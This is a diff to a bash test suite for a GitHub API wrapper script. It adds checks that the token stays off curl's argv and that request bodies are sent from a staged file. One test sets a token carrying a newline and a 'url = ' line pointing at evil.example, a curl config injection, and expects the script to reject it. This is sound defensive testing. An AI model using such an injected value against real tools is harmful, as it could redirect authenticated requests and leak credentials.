@@ -32,7 +32,10 @@ printf '%s\n' \
   '[{"number":3,"title":"Fix login bug","body":"Body text","labels":[{"name":"pipeline:dev"},{"name":"p1"}]},{"number":7,"title":"Add dark mode","body":"","labels":[]}]' \
   > "$CURL_QUEUE"
 
+export CURL_ARGV_LOG="$SANDBOX/curl.argv.log" CURL_HDR_LOG="$SANDBOX/curl.hdr.log"; : > "$CURL_ARGV_LOG"; : > "$CURL_HDR_LOG"
 out="$(bash "$VCS" list-issues)"
+assert_eq 0 "$(grep -c -- "$TEST_TOKEN" "$CURL_ARGV_LOG")" "AC1 list-issues: no curl argv line holds the token"
+assert_eq "$(grep -c . "$CURL_ARGV_LOG")" "$(grep -cF "Authorization: Bearer $TEST_TOKEN" "$CURL_HDR_LOG")" "AC1 list-issues: every call sends the token in the stdin config header"
 assert_contains "$out" '"number": 3'       "list-issues: issue number present"
 assert_contains "$out" '"title": "Fix login bug"' "list-issues: issue title present"
 assert_contains "$out" '"name": "pipeline:dev"'   "list-issues: label name present"
@@ -67,14 +70,25 @@ printf '%s\n' \
   '{"id":100,"body":"Test comment","html_url":"https://github.com/acme/widget/issues/3#issuecomment-100"}' \
   > "$CURL_QUEUE"
 
+: > "$CURL_ARGV_LOG"; : > "$CURL_HDR_LOG"
 out="$(bash "$VCS" comment-issue 3 "validator: CONFIRMED")"
 log="$(cat "$CURL_LOG")"
+assert_eq 0 "$(grep -c -- "$TEST_TOKEN" "$CURL_ARGV_LOG")" "AC1 comment-issue: no curl argv line holds the token"
+assert_eq "$(grep -c . "$CURL_ARGV_LOG")" "$(grep -cF "Authorization: Bearer $TEST_TOKEN" "$CURL_HDR_LOG")" "AC1 comment-issue: every call sends the token in the stdin config header"
+unset CURL_ARGV_LOG CURL_HDR_LOG
 assert_contains "$log" "api.github.com"           "comment-issue: called GitHub API"
 assert_contains "$log" "Authorization: Bearer"    "comment-issue: auth header sent"
 assert_contains "$log" "validator: CONFIRMED"     "comment-issue: body in payload"
 assert_not_contains "$log" "$TEST_TOKEN"          "comment-issue: token not in log"
 assert_not_contains "$out" "$TEST_TOKEN"          "comment-issue: token not in output"
 assert_contains "$out" "issuecomment-100"         "comment-issue: returns html_url on stdout"
+
+# A newline in the token would end the curl config line and smuggle in options.
+: > "$CURL_LOG"
+out="$(GITHUB_TOKEN="$TEST_TOKEN"$'\nurl = "https://evil.example/"' bash "$VCS" list-issues 2>"$SANDBOX/ctl.err")"; rc=$?
+[ "$rc" -ne 0 ] && pass "AC4 a control-character token exits non-zero" || fail "AC4 a control-character token exits non-zero" "rc $rc"
+assert_contains "$(cat "$SANDBOX/ctl.err")" "control character" "AC4 stderr says the token holds a control character"
+assert_eq "" "$(cat "$CURL_LOG")" "AC4 a control-character token makes no curl call"
 
 # ── label-issue (one POST for the additions, one DELETE per removal) ──────────
 : > "$CURL_LOG"
@@ -1576,15 +1590,15 @@ unset GITHUB_TOKEN
 # ── #451: no JSON body on argv in the github-api arm ─────────────────────────
 # A `-d "$payload"` hands the whole body to curl as one argv element, which
 # Linux caps at 128 KiB (a body under the raw 120,000-byte cap can escape past
-# it). Bodies go through --data-binary @- from a staged file instead
+# it). Bodies go through --data-binary @<file> from a staged file instead
 # (_gh_http). The arm is `_github_api()` plus the transport `_gh_http()`.
 _ga_arm="$(awk '/^(_github_api|_gh_http)\(\) \{/ { on = 1 } on { print } on && /^\}/ { on = 0 }' "$VCS")"
 [ -n "$_ga_arm" ] && pass "#451 guard: located the github-api arm" \
   || fail "#451 guard: located the github-api arm" "no _github_api() function found in pipeline-vcs.sh"
 assert_eq "0" "$(printf '%s\n' "$_ga_arm" | grep -cE -- '(^|[[:space:]])-d[[:space:]]+"|--data(-raw|-urlencode)?[[:space:]]')" \
   "#451 guard: no -d/--data body argument remains in the github-api arm"
-assert_contains "$_ga_arm" 'data-binary @-' \
-  "#451 guard: the arm sends bodies with --data-binary @-"
+assert_contains "$_ga_arm" 'data-binary @"$_data"' \
+  "#451 guard: the arm sends bodies with --data-binary @<file>"
 
 # ── #451: _vcs_shared_normalize_comments rejects a bad page ──────────────────
 # The function body is cut out of the script (sourcing it would run the CLI).
